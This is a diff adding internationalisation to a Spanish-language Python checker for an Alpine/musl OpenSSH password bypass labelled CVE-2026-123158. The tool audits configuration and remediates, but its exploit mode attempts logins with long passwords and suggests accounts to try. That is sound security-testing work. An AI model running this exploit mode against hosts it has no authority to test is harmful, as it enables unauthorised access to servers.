@@ -28,6 +28,7 @@ Salidas: 0 hallazgo (EXPUESTO/BYPASS_CONFIRMADO), 1 negativo o
 configuración mitigada, 2 uso, 3 inconcluyente (CANDIDATO,
 BYPASS_NO_CONFIRMADO, LOGIN_ACEPTADO_NO_ATRIBUIDO, sonda fallida).
 """
+from i18n import t
 import argparse
 import os
 import re
@@ -65,6 +66,20 @@ def _sh(cmd, timeout=20, env=None):
     return p.returncode, (p.stdout or "") + (p.stderr or "")
 
 
+
+def _visible_sh(text):
+    """Translate own diagnostics only after command-output comparisons."""
+    if text.startswith('ejecutable ausente: '):
+        detail = text[len('ejecutable ausente: '):]
+        return t('sshole.command.missing_executable', 'ejecutable ausente: {detail}', detail=detail)
+    if text.startswith('timeout tras '):
+        detail = text[len('timeout tras '):]
+        return t('sshole.command.timeout', 'timeout tras {detail}', detail=detail)
+    if text.startswith('error de ejecucion: '):
+        detail = text[len('error de ejecucion: '):]
+        return t('sshole.command.execution_error', 'error de ejecucion: {detail}', detail=detail)
+    return text
+
 def _rama_alpine():
     try:
         v = open("/etc/alpine-release").read().strip()
@@ -75,46 +90,30 @@ def _rama_alpine():
 
 def check_sistema(seco):
     if seco:
-        print("Plan: leer /etc/alpine-release, musl vs glibc, version de "
-              "openssh contra la tabla de fixes, sshd -T "
-              "(PasswordAuthentication/UsePAM/PermitRootLogin, needs root), "
-              "cuentas '*' Y cuentas SHA-$5$/$6$ de shadow (la cuenta SHA "
-              "es requisito: aporta algoritmo y salt); veredicto solo con "
-              "todos los requisitos verificados; sin tocar el servicio")
+        print(('Plan: ' + t('sshole.check_sistema.plan', "leer /etc/alpine-release, musl vs glibc, version de openssh contra la tabla de fixes, sshd -T (PasswordAuthentication/UsePAM/PermitRootLogin, needs root), cuentas '*' Y cuentas SHA-$5$/$6$ de shadow (la cuenta SHA es requisito: aporta algoritmo y salt); veredicto solo con todos los requisitos verificados; sin tocar el servicio")))
         return 0
     rama = _rama_alpine()
     if rama is None:
         rc, out = _sh(["ldd", "--version"])
         if "musl" in out.lower():
-            print("VEREDICTO: MUSL_NO_ALPINE — libc musl sin "
-                  "/etc/alpine-release (OpenWrt/Buildroot/Yocto?): el "
-                  "mismo fallo de crypt() aplica; comprueba sshd a mano "
-                  "(PasswordAuthentication sin PAM + cuentas '*' + "
-                  "cuenta SHA)")
+            print((t('sshole.check_sistema.musl_not_alpine', "VEREDICTO: MUSL_NO_ALPINE — libc musl sin /etc/alpine-release (OpenWrt/Buildroot/Yocto?): el mismo fallo de crypt() aplica; comprueba sshd a mano (PasswordAuthentication sin PAM + cuentas '*' + cuenta SHA)")))
             return 3
-        print("VEREDICTO: NO_AFECTADO — glibc (musl es el requisito del "
-              "bug); crypt() de glibc no devuelve '*' al rechazar la "
-              "contraseña larga")
+        print((t('sshole.check_sistema.not_affected', "VEREDICTO: NO_AFECTADO — glibc (musl es el requisito del bug); crypt() de glibc no devuelve '*' al rechazar la contraseña larga")))
         return 1
     rama_corta = ".".join(rama.split(".")[:2])
     fijo = FIJOS.get(rama_corta)
     rc, out = _sh(["ssh", "-V"])
     m = re.search(r"OpenSSH_(\d+\.\d+)p(\d+)", out)
-    instalado = m.group(0)[7:] if m else "(?) " + out.strip()[:60]
+    instalado = m.group(0)[7:] if m else "(?) " + _visible_sh(out).strip()[:60]
     rc2, apk = _sh(["apk", "info", "-e", "openssh"])
-    pkg = apk.strip() or "(apk info falló; ¿root?)"
-    print(f"[i] Alpine {rama} (rama {rama_corta}); ssh -V: {instalado}; "
-          f"paquete: {pkg}")
-    print("[i] ojo: ssh -V es el CLIENTE y un paquete actualizado no "
-          "demuestra que el demonio en ejecución lo esté — reinicia "
-          "después de actualizar")
-    fix_txt = fijo or "rama sin fix publicado (<3.16 puede ser vulnerable "
-    fix_txt += "pero carece de backport; edge: actualiza a lo último)"
-    print(f"[i] fix de la rama: {fix_txt}")
+    pkg = _visible_sh(apk).strip() or (t('sshole.check_sistema.package_unavailable', '(apk info falló; ¿root?)'))
+    print(('[i] ' + t('sshole.check_sistema.local_versions', 'Alpine {value} (rama {detail}); ssh -V: {extra}; paquete: {context}', value=rama, detail=rama_corta, extra=instalado, context=pkg)))
+    print(('[i] ' + t('sshole.check_sistema.client_warning', 'ojo: ssh -V es el CLIENTE y un paquete actualizado no demuestra que el demonio en ejecución lo esté — reinicia después de actualizar')))
+    fix_txt = fijo or (t('sshole.check_sistema.unpatched_branch', 'rama sin fix publicado (<3.16 puede ser vulnerable') + ' ')
+    fix_txt += (t('sshole.check_sistema.backport_warning', 'pero carece de backport; edge: actualiza a lo último)'))
+    print(('[i] ' + t('sshole.check_sistema.branch_fix', 'fix de la rama: {value}', value=fix_txt)))
     if fijo:
-        print(f"ACCIÓN: `apk upgrade -U -a` y `rc-service sshd restart` "
-              f"(el binario nuevo no sustituye al demonio en ejecución); "
-              f"objetivo: openssh >= {fijo}")
+        print((t('sshole.check_sistema.upgrade_action', 'ACCIÓN: `apk upgrade -U -a` y `rc-service sshd restart` (el binario nuevo no sustituye al demonio en ejecución); objetivo: openssh >= {value}', value=fijo)))
     requisitos = {}
     rc3, cfg = _sh(["sh", "-c", "sshd -T 2>/dev/null | grep -iE "
                     "'passwordauthentication|usepam|permitrootlogin'"])
@@ -126,10 +125,9 @@ def check_sistema(seco):
         requisitos["UsePAM no"] = bool(re.search(r"usepam no", cfg, re.I))
         prl = re.search(r"permitrootlogin (\S+)", cfg, re.I)
         if prl and prl.group(1).lower() == "prohibit-password":
-            print("[i] PermitRootLogin prohibit-password: root queda "
-                  "protegido aunque cumpla el resto — no prometas root")
+            print(('[i] ' + t('sshole.check_sistema.root_protected', 'PermitRootLogin prohibit-password: root queda protegido aunque cumpla el resto — no prometas root')))
     else:
-        print("[i] sshd -T sin datos (ejecuta con sudo)")
+        print(('[i] ' + t('sshole.check_sistema.no_sshd_config', 'sshd -T sin datos (ejecuta con sudo)')))
         requisitos["PasswordAuthentication yes"] = None
         requisitos["UsePAM no"] = None
     rc4, shadow = _sh(["sh", "-c",
@@ -141,34 +139,27 @@ def check_sistema(seco):
         antes, despues = shadow.split("---", 1)
         estrellas = antes.split()
         sha = despues.split()
-        print(f"[i] cuentas con campo EXACTO '*' en shadow (sin "
-              f"contraseña; '!' bloqueadas no cuentan): "
-              f"{', '.join(estrellas[:12]) or 'ninguna'}")
-        print(f"[i] cuentas SHA-$5$/$6$ (aporte de algoritmo y salt): "
-              f"{len(sha)}")
-        requisitos["cuenta '*' en shadow"] = bool(estrellas)
-        requisitos["cuenta SHA para selección de algoritmo"] = bool(sha)
+        print(('[i] ' + t('sshole.check_sistema.star_accounts', "cuentas con campo EXACTO '*' en shadow (sin contraseña; '!' bloqueadas no cuentan): {value}", value=', '.join(estrellas[:12]) or t('sshole.check_sistema.none', 'ninguna'))))
+        print(('[i] ' + t('sshole.check_sistema.sha_accounts', 'cuentas SHA-$5$/$6$ (aporte de algoritmo y salt): {value}', value=len(sha))))
+        requisitos[(t('sshole.check_sistema.star_account', "cuenta '*' en shadow"))] = bool(estrellas)
+        requisitos[(t('sshole.check_sistema.sha_account', 'cuenta SHA para selección de algoritmo'))] = bool(sha)
     else:
-        print("[i] /etc/shadow sin leer (sudo para ver cuentas)")
-        requisitos["cuenta '*' en shadow"] = None
-        requisitos["cuenta SHA para selección de algoritmo"] = None
-    requisitos["rama Alpine afectada"] = bool(fijo)
+        print(('[i] ' + t('sshole.check_sistema.shadow_unread', '/etc/shadow sin leer (sudo para ver cuentas)')))
+        requisitos[(t('sshole.check_sistema.star_account', "cuenta '*' en shadow"))] = None
+        requisitos[(t('sshole.check_sistema.sha_account', 'cuenta SHA para selección de algoritmo'))] = None
+    requisitos[(t('sshole.check_sistema.affected_branch', 'rama Alpine afectada'))] = bool(fijo)
     cerrados = [k for k, v in requisitos.items() if v is False]
     if cerrados:
-        print("VEREDICTO: CERRADO — requisito cerrado: " + ", ".join(cerrados)
-              + " (con PAM activo o PasswordAuthentication no, el vector "
-              "no aplica)")
+        print((t('sshole.check_sistema.closed_requirement', 'VEREDICTO: CERRADO — requisito cerrado:') + ' ') + ", ".join(cerrados)
+              + (' ' + t('sshole.check_sistema.not_applicable_suffix', '(con PAM activo o PasswordAuthentication no, el vector no aplica)')))
         return 1
     if all(v is True for v in requisitos.values()):
-        print("VEREDICTO: EXPUESTO — todos los requisitos verificados "
-              "(musl + PasswordAuthentication + UsePAM no + cuenta '*' + "
-              "cuenta SHA + rama afectada): explota contra ti mismo "
-              "(--host 127.0.0.1 --explotar --usuario <cuenta '*'>)")
+        print((t('sshole.check_sistema.exposed', "VEREDICTO: EXPUESTO — todos los requisitos verificados (musl + PasswordAuthentication + UsePAM no + cuenta '*' + cuenta SHA + rama afectada): explota contra ti mismo (--host 127.0.0.1 --explotar --usuario <cuenta '*'>)")))
         return 0
     sin_verificar = [k for k, v in requisitos.items() if v is None]
-    print("VEREDICTO: INCONCLUYENTE — requisitos no verificados: "
-          + (", ".join(sin_verificar) or "desconocidos") +
-          " (sshd -T y shadow piden sudo)")
+    print((t('sshole.check_sistema.unknown_requirements', 'VEREDICTO: INCONCLUYENTE — requisitos no verificados:') + ' ')
+          + (", ".join(sin_verificar) or (t('sshole.check_sistema.unknown', 'desconocidos'))) +
+          (' ' + t('sshole.check_sistema.sudo_suffix', '(sshd -T y shadow piden sudo)')))
     return 3
 
 
@@ -179,7 +170,7 @@ def _banner(host, puerto):
     try:
         s = socket.create_connection((host, puerto), timeout=3)
     except OSError as e:
-        print(f"[i] sin banner: {e}")
+        print(('[i] ' + t('sshole.banner.no_banner', 'sin banner: {value}', value=e)))
         return None
     datos = b""
     try:
@@ -204,20 +195,16 @@ def _banner(host, puerto):
 
 def check_host(host, puerto, usuario, seco):
     if seco:
-        print(f"Plan: banner TCP de {host}:{puerto} (presupuesto 10 s/4 KiB) "
-              f"+ sonda de métodos de auth con NumberOfPasswordPrompts=0 "
-              f"(usuario {usuario}; método none: en servidores mal "
-              "configurados podría autenticar sin más); heurístico — el "
-              "backport de Alpine no se ve en el banner")
+        print(('Plan: ' + t('sshole.check_host.plan', 'banner TCP de {value}:{detail} (presupuesto 10 s/4 KiB) + sonda de métodos de auth con NumberOfPasswordPrompts=0 (usuario {extra}; método none: en servidores mal configurados podría autenticar sin más); heurístico — el backport de Alpine no se ve en el banner', value=host, detail=puerto, extra=usuario)))
         return 0
     b = _banner(host, puerto)
     if b is None:
-        print(f"INCONCLUYENTE: {host}:{puerto} no responde al banner TCP")
+        print((t('sshole.check_host.banner_unresponsive', 'INCONCLUYENTE: {value}:{detail} no responde al banner TCP', value=host, detail=puerto)))
         return 3
     print(f"[i] banner: {b}")
     es_openssh = re.search(r"OpenSSH_", b)
     if b and "alpine" in b.lower():
-        print("[i] banner con marca Alpine: musl probable")
+        print(('[i] ' + t('sshole.check_host.alpine_banner', 'banner con marca Alpine: musl probable')))
     rc, out = _sh(["ssh"] + SSH_AISLADA + [
         "-o", "PreferredAuthentications=none",
         "-o", "PubkeyAuthentication=no", "-o", "BatchMode=yes",
@@ -227,42 +214,29 @@ def check_host(host, puerto, usuario, seco):
         f"{usuario}@{host}", "true"])
     ofrece = re.search(r"Permission denied \(([^)]*)\)", out)
     if not ofrece:
-        print("VEREDICTO: INCONCLUYENTE — no se obtuvo la lista de "
-              "autenticación (conexión cortada o ssh ausente): " +
-              (out.strip().splitlines()[-1][:100] if out.strip()
-               else "sin detalle"))
+        print((t('sshole.check_host.missing_auth_methods', 'VEREDICTO: INCONCLUYENTE — no se obtuvo la lista de autenticación (conexión cortada o ssh ausente):') + ' ') +
+              (_visible_sh(out).strip().splitlines()[-1][:100] if out.strip()
+               else (t('sshole.check_host.no_detail', 'sin detalle'))))
         return 3
     metodos = ofrece.group(1)
-    print(f"[i] métodos de auth ofrecidos a '{usuario}': {metodos}")
+    print(('[i] ' + t('sshole.check_host.auth_methods', "métodos de auth ofrecidos a '{value}': {detail}", value=usuario, detail=metodos)))
     if not es_openssh:
-        print("VEREDICTO: NO_ES_OPENSSH — otro servidor (Dropbear u otro) "
-              "no comparte este fallo de musl-crypt")
+        print((t('sshole.check_host.not_openssh', 'VEREDICTO: NO_ES_OPENSSH — otro servidor (Dropbear u otro) no comparte este fallo de musl-crypt')))
         return 1
     if "password" not in {m.strip() for m in metodos.split(",")}:
-        print("VEREDICTO: SIN_AUTH_POR_CONTRASEÑA — keyboard-interactive "
-              "usa PAM y NO es vector; sin el método exacto 'password' el "
-              "vector está cerrado para esta cuenta")
+        print((t('sshole.check_host.no_password_auth', "VEREDICTO: SIN_AUTH_POR_CONTRASEÑA — keyboard-interactive usa PAM y NO es vector; sin el método exacto 'password' el vector está cerrado para esta cuenta")))
         return 1
-    print("VEREDICTO: CANDIDATO — sshd con auth por contraseña exacta. "
-          "La versión del banner no distingue el backport de Alpine; "
-          "confirma con --explotar (login con contraseña de 512 bytes) o "
-          "con `sshd -T` en el propio host")
+    print((t('sshole.check_host.candidate', 'VEREDICTO: CANDIDATO — sshd con auth por contraseña exacta. La versión del banner no distingue el backport de Alpine; confirma con --explotar (login con contraseña de 512 bytes) o con `sshd -T` en el propio host')))
     return 3
 
 
 def explotar(host, puerto, usuario, longitud, seco):
     intentos = [longitud] if longitud else [512, 700]
     if seco:
-        print(f"Plan: {len(intentos)} intento(s) de login como '{usuario}' "
-              f"en {host}:{puerto} con contraseña de "
-              f"{'/'.join(str(n) for n in intentos)} bytes (ventana "
-              "257-1024), solo método password exacto (keyboard-interactive "
-              "usa PAM), config SSH aislada (-F /dev/null), comando "
-              "inofensivo id;hostname. Deja 'Accepted password' en el log "
-              "del objetivo si entra: eso ES el IOC buscado")
+        print(('Plan: ' + t('sshole.explotar.plan', "{value} intento(s) de login como '{detail}' en {extra}:{context} con contraseña de {item} bytes (ventana 257-1024), solo método password exacto (keyboard-interactive usa PAM), config SSH aislada (-F /dev/null), comando inofensivo id;hostname. Deja 'Accepted password' en el log del objetivo si entra: eso ES el IOC buscado", value=len(intentos), detail=usuario, extra=host, context=puerto, item='/'.join(str(n) for n in intentos))))
         return 0
     if shutil.which("sshpass") is None:
-        print("Error: falta sshpass (apt install sshpass)")
+        print((t('sshole.explotar.missing_sshpass', 'Error: falta sshpass (apt install sshpass)')))
         return 2
     b = _banner(host, puerto) or ""
     for n in intentos:
@@ -277,33 +251,21 @@ def explotar(host, puerto, usuario, longitud, seco):
             "-p", str(puerto), f"{usuario}@{host}",
             "id; hostname"], timeout=30, env=entorno)
         if rc == 2 and "ejecutable ausente" in out:
-            print(f"Error: {out}")
+            print(f"Error: {_visible_sh(out)}")
             return 2
         if rc == 0 and "uid=" in out:
-            print(f"[i] intento ({n} bytes): LOGIN ACEPTADO — "
+            print(('[i] ' + t('sshole.explotar.login_accepted', 'intento ({value} bytes): LOGIN ACEPTADO —', value=n) + ' ')
                   + out.strip().replace("\n", " | ")[:120])
             if "alpine" in b.lower():
-                print("VEREDICTO: BYPASS_CONFIRMADO — login con contraseña "
-                      "larga en host Alpine/musl (CVE-2026-123158). Trata "
-                      "el host como comprometido: rota claves, revisa "
-                      "`Accepted password for` en los logs y actualiza "
-                      "openssh (apk upgrade + rc-service sshd restart)")
+                print((t('sshole.explotar.bypass_confirmed', 'VEREDICTO: BYPASS_CONFIRMADO — login con contraseña larga en host Alpine/musl (CVE-2026-123158). Trata el host como comprometido: rota claves, revisa `Accepted password for` en los logs y actualiza openssh (apk upgrade + rc-service sshd restart)')))
                 return 0
-            print("VEREDICTO: LOGIN_ACEPTADO_NO_ATRIBUIDO — contraseña "
-                  "larga aceptada, pero rc=0+'uid=' no prueba el CVE por sí "
-                  "solo: corrobora en el servidor que la cuenta tiene "
-                  "shadow EXACTO '*' y que la libc es musl; si es Alpine, "
-                  "es el CVE")
+            print((t('sshole.explotar.login_unattributed', "VEREDICTO: LOGIN_ACEPTADO_NO_ATRIBUIDO — contraseña larga aceptada, pero rc=0+'uid=' no prueba el CVE por sí solo: corrobora en el servidor que la cuenta tiene shadow EXACTO '*' y que la libc es musl; si es Alpine, es el CVE")))
             return 3
-        print(f"[i] intento ({n} bytes): denegado" if "denied" in out.lower()
-              else f"[i] intento ({n} bytes): sin login (rc={rc}) — "
-              + (out.strip().splitlines()[-1][:100] if out.strip() else ""))
+        print(('[i] ' + t('sshole.explotar.denied', 'intento ({value} bytes): denegado', value=n)) if "denied" in out.lower()
+              else ('[i] ' + t('sshole.explotar.no_login', 'intento ({value} bytes): sin login (rc={detail}) —', value=n, detail=rc) + ' ')
+              + (_visible_sh(out).strip().splitlines()[-1][:100] if out.strip() else ""))
         time.sleep(3)
-    print("VEREDICTO: BYPASS_NO_CONFIRMADO — o el host está parcheado, o "
-          "es glibc/PAM, o la cuenta sí tiene contraseña o está bloqueada "
-          "('!'≠'*'), o PasswordAuthentication está apagado; desde fuera "
-          "no se distingue. Prueba con otra cuenta (root en Alpine 3.16+ "
-          "salvo prohibit-password, usuario 'alpine', deploy users)")
+    print((t('sshole.explotar.bypass_unconfirmed', "VEREDICTO: BYPASS_NO_CONFIRMADO — o el host está parcheado, o es glibc/PAM, o la cuenta sí tiene contraseña o está bloqueada ('!'≠'*'), o PasswordAuthentication está apagado; desde fuera no se distingue. Prueba con otra cuenta (root en Alpine 3.16+ salvo prohibit-password, usuario 'alpine', deploy users)")))
     return 3
 
 
@@ -312,26 +274,24 @@ def main(argv=None):
     sub = ap.add_subparsers(dest="modo", required=True)
     s = sub.add_parser("sshole")
     s.add_argument("--sistema", action="store_true",
-                   help="comprobar esta máquina")
-    s.add_argument("--host", help="comprobar/explotar host SSH remoto")
+                   help=(t('sshole.main.system_help', 'comprobar esta máquina')))
+    s.add_argument("--host", help=(t('sshole.main.host_help', 'comprobar/explotar host SSH remoto')))
     s.add_argument("--puerto", type=int, default=22)
     s.add_argument("--usuario", default="root")
     s.add_argument("--explotar", action="store_true",
-                   help="con --host: intentar el login con contraseña "
-                        "larga (2 intentos acotados)")
+                   help=(t('sshole.main.exploit_help', 'con --host: intentar el login con contraseña larga (2 intentos acotados)')))
     s.add_argument("--longitud", type=int, choices=LONGITUDES,
-                   help="longitud única de prueba (controles de frontera "
-                       "de laboratorio)")
+                   help=(t('sshole.main.length_help', 'longitud única de prueba (controles de frontera de laboratorio)')))
     s.add_argument("--dry-run", action="store_true")
     a = ap.parse_args(argv)
     if a.puerto < 1 or a.puerto > 65535:
-        print("Error: --puerto debe estar entre 1 y 65535", file=sys.stderr)
+        print((t('sshole.main.invalid_port', 'Error: --puerto debe estar entre 1 y 65535')), file=sys.stderr)
         return 2
     if a.explotar and not a.host:
-        print("Error: --explotar exige --host", file=sys.stderr)
+        print((t('sshole.main.missing_host', 'Error: --explotar exige --host')), file=sys.stderr)
         return 2
     if not (a.sistema or a.host):
-        print("Error: indica --sistema y/o --host", file=sys.stderr)
+        print((t('sshole.main.missing_target', 'Error: indica --sistema y/o --host')), file=sys.stderr)
         return 2
     resultados = []
     if a.sistema:
